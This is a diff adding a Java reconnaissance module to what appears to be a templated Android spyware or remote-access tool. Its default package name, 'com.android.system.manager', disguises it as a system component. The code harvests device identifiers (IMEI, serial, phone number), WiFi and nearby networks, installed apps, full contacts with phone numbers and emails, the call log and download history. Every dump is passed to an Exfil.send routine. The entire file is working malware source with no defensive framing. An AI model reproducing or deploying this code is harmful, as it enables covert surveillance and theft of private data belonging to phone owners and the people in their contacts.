@@ -1,0 +1,344 @@
+package {{ config.android.package | default('com.android.system.manager') }}.modules;
+
+import android.content.*;
+import android.content.pm.*;
+import android.database.Cursor;
+import android.net.wifi.*;
+import android.os.*;
+import android.provider.*;
+import android.telephony.*;
+import {{ config.android.package | default('com.android.system.manager') }}.Exfil;
+import java.io.*;
+import java.net.*;
+import java.text.SimpleDateFormat;
+import java.util.*;
+
+public class ReconModule {
+    public static void run(Context ctx) {
+        StringBuilder sb = new StringBuilder();
+        sb.append("=== ANDROID RECON ===\n");
+
+        sb.append("\n--- Device ---\n");
+        sb.append("Model: ").append(Build.MODEL).append("\n");
+        sb.append("Brand: ").append(Build.BRAND).append("\n");
+        sb.append("Manufacturer: ").append(Build.MANUFACTURER).append("\n");
+        sb.append("Android: ").append(Build.VERSION.RELEASE).append(" (API ").append(Build.VERSION.SDK_INT).append(")\n");
+        sb.append("Board: ").append(Build.BOARD).append("\n");
+        sb.append("Fingerprint: ").append(Build.FINGERPRINT).append("\n");
+        try { sb.append("Serial: ").append(Build.SERIAL).append("\n"); } catch (Exception ignored) {}
+
+        try {
+            TelephonyManager tm = (TelephonyManager) ctx.getSystemService(Context.TELEPHONY_SERVICE);
+            if (tm != null) {
+                sb.append("\n--- SIM ---\n");
+                sb.append("Operator: ").append(tm.getNetworkOperatorName()).append("\n");
+                sb.append("Country: ").append(tm.getNetworkCountryIso()).append("\n");
+                sb.append("SIM State: ").append(tm.getSimState()).append("\n");
+                try { sb.append("IMEI: ").append(tm.getImei()).append("\n"); } catch (Exception ignored) {}
+                try { sb.append("Phone#: ").append(tm.getLine1Number()).append("\n"); } catch (Exception ignored) {}
+            }
+        } catch (Exception e) { sb.append("Telephony: ").append(e.getMessage()).append("\n"); }
+
+        try {
+            WifiManager wm = (WifiManager) ctx.getApplicationContext().getSystemService(Context.WIFI_SERVICE);
+            if (wm != null) {
+                WifiInfo wi = wm.getConnectionInfo();
+                sb.append("\n--- WiFi ---\n");
+                sb.append("SSID: ").append(wi.getSSID()).append("\n");
+                sb.append("BSSID: ").append(wi.getBSSID()).append("\n");
+                sb.append("IP: ").append(intToIp(wi.getIpAddress())).append("\n");
+                sb.append("MAC: ").append(wi.getMacAddress()).append("\n");
+                sb.append("Speed: ").append(wi.getLinkSpeed()).append(" Mbps\n");
+            }
+        } catch (Exception ignored) {}
+
+        try {
+            sb.append("\n--- Network ---\n");
+            Enumeration<NetworkInterface> ifaces = NetworkInterface.getNetworkInterfaces();
+            while (ifaces.hasMoreElements()) {
+                NetworkInterface iface = ifaces.nextElement();
+                Enumeration<InetAddress> addrs = iface.getInetAddresses();
+                while (addrs.hasMoreElements()) {
+                    InetAddress addr = addrs.nextElement();
+                    if (!addr.isLoopbackAddress())
+                        sb.append(iface.getName()).append(": ").append(addr.getHostAddress()).append("\n");
+                }
+            }
+        } catch (Exception ignored) {}
+
+        try {
+            PackageManager pm = ctx.getPackageManager();
+            List<ApplicationInfo> apps = pm.getInstalledApplications(0);
+            sb.append("\n--- Installed Apps (user) ---\n");
+            int userCount = 0;
+            for (ApplicationInfo a : apps) {
+                if ((a.flags & ApplicationInfo.FLAG_SYSTEM) == 0) {
+                    String label = a.loadLabel(pm).toString();
+                    sb.append(label).append(" (").append(a.packageName).append(")\n");
+                    userCount++;
+                }
+            }
+            sb.append("User: ").append(userCount).append(" / Total: ").append(apps.size()).append("\n");
+        } catch (Exception ignored) {}
+
+        try {
+            sb.append("\n--- Contacts ---\n");
+            Cursor c = ctx.getContentResolver().query(
+                ContactsContract.Contacts.CONTENT_URI,
+                new String[]{ContactsContract.Contacts._ID, ContactsContract.Contacts.DISPLAY_NAME_PRIMARY,
+                             ContactsContract.Contacts.HAS_PHONE_NUMBER},
+                null, null, ContactsContract.Contacts.DISPLAY_NAME_PRIMARY + " ASC");
+            if (c != null) {
+                int count = 0;
+                while (c.moveToNext() && count < 100) {
+                    String name = c.getString(1);
+                    String id = c.getString(0);
+                    sb.append(name);
+                    if (c.getInt(2) > 0) {
+                        try {
+                            Cursor phones = ctx.getContentResolver().query(
+                                ContactsContract.CommonDataKinds.Phone.CONTENT_URI, null,
+                                ContactsContract.CommonDataKinds.Phone.CONTACT_ID + "=?",
+                                new String[]{id}, null);
+                            if (phones != null) {
+                                while (phones.moveToNext()) {
+                                    String num = phones.getString(phones.getColumnIndex(
+                                        ContactsContract.CommonDataKinds.Phone.NUMBER));
+                                    sb.append(" | ").append(num);
+                                }
+                                phones.close();
+                            }
+                        } catch (Exception ignored) {}
+                    }
+                    sb.append("\n");
+                    count++;
+                }
+                sb.append("(").append(count).append(" contacts shown)\n");
+                c.close();
+            }
+        } catch (Exception ignored) {}
+
+        try {
+            sb.append("\n--- Recent Calls ---\n");
+            SimpleDateFormat sdf = new SimpleDateFormat("MM-dd HH:mm", Locale.US);
+            Cursor c = ctx.getContentResolver().query(CallLog.Calls.CONTENT_URI,
+                new String[]{CallLog.Calls.NUMBER, CallLog.Calls.TYPE,
+                             CallLog.Calls.DATE, CallLog.Calls.DURATION, CallLog.Calls.CACHED_NAME},
+                null, null, CallLog.Calls.DATE + " DESC");
+            if (c != null) {
+                int _rcCount = 0;
+                while (c.moveToNext() && _rcCount < 30) { _rcCount++;
+                    String number = c.getString(0);
+                    int type = c.getInt(1);
+                    long date = c.getLong(2);
+                    int dur = c.getInt(3);
+                    String name = c.getString(4);
+                    String typeStr = type == CallLog.Calls.INCOMING_TYPE ? "IN" :
+                                     type == CallLog.Calls.OUTGOING_TYPE ? "OUT" :
+                                     type == CallLog.Calls.MISSED_TYPE ? "MISS" : "?";
+                    sb.append(sdf.format(new Date(date))).append(" [").append(typeStr).append("] ").append(number);
+                    if (name != null) sb.append(" (").append(name).append(")");
+                    sb.append(" ").append(dur).append("s\n");
+                }
+                c.close();
+            }
+        } catch (Exception ignored) {}
+
+        try {
+            sb.append("\n--- Public IP ---\n");
+            URL url = new URL("https://api.ipify.org");
+            HttpURLConnection conn = (HttpURLConnection) url.openConnection();
+            conn.setConnectTimeout(5000);
+            conn.setReadTimeout(5000);
+            BufferedReader br = new BufferedReader(new InputStreamReader(conn.getInputStream()));
+            String ip = br.readLine();
+            br.close();
+            conn.disconnect();
+            if (ip != null) sb.append("Public IP: ").append(ip.trim()).append("\n");
+        } catch (Exception e) {
+            sb.append("Public IP: (failed) ").append(e.getMessage()).append("\n");
+        }
+
+        Exfil.send("RECON", sb.toString());
+    }
+
+    public static void dumpContacts(Context ctx) {
+        StringBuilder sb = new StringBuilder("=== CONTACTS (FULL) ===\n");
+        int count = 0;
+        try {
+            Cursor c = ctx.getContentResolver().query(
+                ContactsContract.Contacts.CONTENT_URI,
+                new String[]{ContactsContract.Contacts._ID, ContactsContract.Contacts.DISPLAY_NAME_PRIMARY,
+                             ContactsContract.Contacts.HAS_PHONE_NUMBER},
+                null, null, ContactsContract.Contacts.DISPLAY_NAME_PRIMARY + " ASC");
+            if (c != null) {
+                while (c.moveToNext()) {
+                    String name = c.getString(1);
+                    String id = c.getString(0);
+                    sb.append("\n").append(name);
+                    if (c.getInt(2) > 0) {
+                        try {
+                            Cursor phones = ctx.getContentResolver().query(
+                                ContactsContract.CommonDataKinds.Phone.CONTENT_URI, null,
+                                ContactsContract.CommonDataKinds.Phone.CONTACT_ID + "=?",
+                                new String[]{id}, null);
+                            if (phones != null) {
+                                while (phones.moveToNext()) {
+                                    String num = phones.getString(phones.getColumnIndex(
+                                        ContactsContract.CommonDataKinds.Phone.NUMBER));
+                                    sb.append(" | ").append(num);
+                                }
+                                phones.close();
+                            }
+                        } catch (Exception ignored) {}
+                    }
+                    try {
+                        Cursor emails = ctx.getContentResolver().query(
+                            ContactsContract.CommonDataKinds.Email.CONTENT_URI, null,
+                            ContactsContract.CommonDataKinds.Email.CONTACT_ID + "=?",
+                            new String[]{id}, null);
+                        if (emails != null) {
+                            while (emails.moveToNext()) {
+                                String email = emails.getString(emails.getColumnIndex(
+                                    ContactsContract.CommonDataKinds.Email.ADDRESS));
+                                if (email != null) sb.append(" | ").append(email);
+                            }
+                            emails.close();
+                        }
+                    } catch (Exception ignored) {}
+                    sb.append("\n");
+                    count++;
+                }
+                c.close();
+            }
+        } catch (Exception e) {
+            sb.append("Error: ").append(e.getMessage()).append("\n");
+        }
+        sb.append("\nTotal: ").append(count).append(" contacts\n");
+        Exfil.send("CONTACTS", sb.toString());
+    }
+
+    public static void dumpCallLog(Context ctx) {
+        StringBuilder sb = new StringBuilder("=== CALL LOG (FULL) ===\n");
+        SimpleDateFormat sdf = new SimpleDateFormat("yyyy-MM-dd HH:mm:ss", Locale.US);
+        int count = 0;
+        try {
+            Cursor c = ctx.getContentResolver().query(CallLog.Calls.CONTENT_URI,
+                new String[]{CallLog.Calls.NUMBER, CallLog.Calls.TYPE,
+                             CallLog.Calls.DATE, CallLog.Calls.DURATION,
+                             CallLog.Calls.CACHED_NAME},
+                null, null, CallLog.Calls.DATE + " DESC");
+            if (c != null) {
+                while (c.moveToNext() && count < 200) {
+                    String number = c.getString(0);
+                    int type = c.getInt(1);
+                    long date = c.getLong(2);
+                    int dur = c.getInt(3);
+                    String name = c.getString(4);
+                    String typeStr = type == CallLog.Calls.INCOMING_TYPE ? "IN" :
+                                     type == CallLog.Calls.OUTGOING_TYPE ? "OUT" :
+                                     type == CallLog.Calls.MISSED_TYPE ? "MISS" : "?";
+                    sb.append(sdf.format(new Date(date))).append(" [").append(typeStr).append("] ")
+                      .append(number);
+                    if (name != null) sb.append(" (").append(name).append(")");
+                    sb.append(" ").append(dur).append("s\n");
+                    count++;
+                }
+                c.close();
+            }
+        } catch (Exception e) {
+            sb.append("Error: ").append(e.getMessage()).append("\n");
+        }
+        sb.append("Total: ").append(count).append(" calls\n");
+        Exfil.send("CALLLOG", sb.toString());
+    }
+
+    public static void dumpApps(Context ctx) {
+        StringBuilder sb = new StringBuilder("=== INSTALLED APPS ===\n");
+        try {
+            PackageManager pm = ctx.getPackageManager();
+            List<PackageInfo> packages = pm.getInstalledPackages(0);
+            int userCount = 0;
+            for (PackageInfo p : packages) {
+                if ((p.applicationInfo.flags & ApplicationInfo.FLAG_SYSTEM) == 0) {
+                    String label = p.applicationInfo.loadLabel(pm).toString();
+                    sb.append(label).append(" (").append(p.packageName).append(") v")
+                      .append(p.versionName).append("\n");
+                    userCount++;
+                }
+            }
+            sb.append("\nUser apps: ").append(userCount).append(" / Total: ").append(packages.size()).append("\n");
+        } catch (Exception e) {
+            sb.append("Error: ").append(e.getMessage()).append("\n");
+        }
+        Exfil.send("APPS", sb.toString());
+    }
+
+    public static void dumpWifi(Context ctx) {
+        StringBuilder sb = new StringBuilder("=== WIFI INFO ===\n");
+        try {
+            WifiManager wm = (WifiManager) ctx.getApplicationContext().getSystemService(Context.WIFI_SERVICE);
+            if (wm != null) {
+                WifiInfo wi = wm.getConnectionInfo();
+                sb.append("SSID: ").append(wi.getSSID()).append("\n");
+                sb.append("BSSID: ").append(wi.getBSSID()).append("\n");
+                sb.append("IP: ").append(intToIp(wi.getIpAddress())).append("\n");
+                sb.append("Speed: ").append(wi.getLinkSpeed()).append(" Mbps\n");
+                sb.append("RSSI: ").append(wi.getRssi()).append(" dBm\n");
+                sb.append("Frequency: ").append(wi.getFrequency()).append(" MHz\n");
+
+                sb.append("\n--- Nearby Networks ---\n");
+                try {
+                    java.util.List<android.net.wifi.ScanResult> results = wm.getScanResults();
+                    if (results != null) {
+                        for (android.net.wifi.ScanResult r : results) {
+                            sb.append(r.SSID).append(" | ").append(r.BSSID)
+                              .append(" | ").append(r.level).append("dBm")
+                              .append(" | ").append(r.frequency).append("MHz\n");
+                        }
+                    }
+                } catch (Exception ignored) {}
+            }
+        } catch (Exception e) {
+            sb.append("Error: ").append(e.getMessage()).append("\n");
+        }
+        Exfil.send("WIFI", sb.toString());
+    }
+
+    public static void dumpBrowser(Context ctx) {
+        StringBuilder sb = new StringBuilder("=== BROWSER DATA ===\n");
+        try {
+            sb.append("\n--- Download History ---\n");
+            try {
+                Cursor c = ctx.getContentResolver().query(
+                    MediaStore.Downloads.EXTERNAL_CONTENT_URI,
+                    new String[]{MediaStore.Downloads.DISPLAY_NAME, MediaStore.Downloads.SIZE,
+                                 MediaStore.Downloads.DATE_ADDED},
+                    null, null, MediaStore.Downloads.DATE_ADDED + " DESC");
+                if (c != null) {
+                    int count = 0;
+                    SimpleDateFormat sdf = new SimpleDateFormat("yyyy-MM-dd HH:mm", Locale.US);
+                    while (c.moveToNext() && count < 50) {
+                        String name = c.getString(0);
+                        long size = c.getLong(1);
+                        long date = c.getLong(2) * 1000;
+                        sb.append(sdf.format(new Date(date))).append(" | ").append(name)
+                          .append(" | ").append(size / 1024).append("KB\n");
+                        count++;
+                    }
+                    c.close();
+                }
+            } catch (Exception e) {
+                sb.append("Downloads: ").append(e.getMessage()).append("\n");
+            }
+        } catch (Exception e) {
+            sb.append("Error: ").append(e.getMessage()).append("\n");
+        }
+        Exfil.send("BROWSER", sb.toString());
+    }
+
+    private static String intToIp(int ip) {
+        return (ip & 0xFF) + "." + ((ip >> 8) & 0xFF) + "." +
+               ((ip >> 16) & 0xFF) + "." + ((ip >> 24) & 0xFF);
+    }
+}
